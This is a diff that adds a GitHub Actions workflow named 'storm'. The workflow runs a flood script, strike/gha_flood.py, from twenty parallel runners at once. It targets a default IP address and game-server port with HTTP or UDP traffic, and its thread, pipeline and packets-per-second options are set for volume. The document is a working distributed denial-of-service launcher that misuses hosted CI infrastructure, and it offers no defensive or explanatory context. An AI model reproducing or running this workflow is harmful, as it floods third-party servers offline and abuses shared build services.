@@ -1,0 +1,43 @@
+name: storm
+
+on:
+  workflow_dispatch:
+    inputs:
+      host:
+        description: target IP
+        default: '185.169.134.154'
+      port:
+        default: '30120'
+      secs:
+        default: '90'
+      mode:
+        description: http or udp
+        default: 'http'
+      threads:
+        default: '64'
+      pipeline:
+        default: '16'
+      pps:
+        default: '0'
+      path:
+        default: '/info.json'
+      mb:
+        default: '64'
+
+jobs:
+  storm:
+    runs-on: ubuntu-latest
+    timeout-minutes: 75
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
+    steps:
+      - uses: actions/checkout@v4
+      - name: storm
+        run: |
+          python3 strike/gha_flood.py --host "${{ inputs.host }}" --port "${{ inputs.port }}" \
+            --secs "${{ inputs.secs }}" --mode "${{ inputs.mode }}" --threads "${{ inputs.threads }}" \
+            --pipeline "${{ inputs.pipeline }}" --pps "${{ inputs.pps }}" --path "${{ inputs.path }}" \
+            --mb "${{ inputs.mb }}" --label "shard${{ matrix.shard }}"
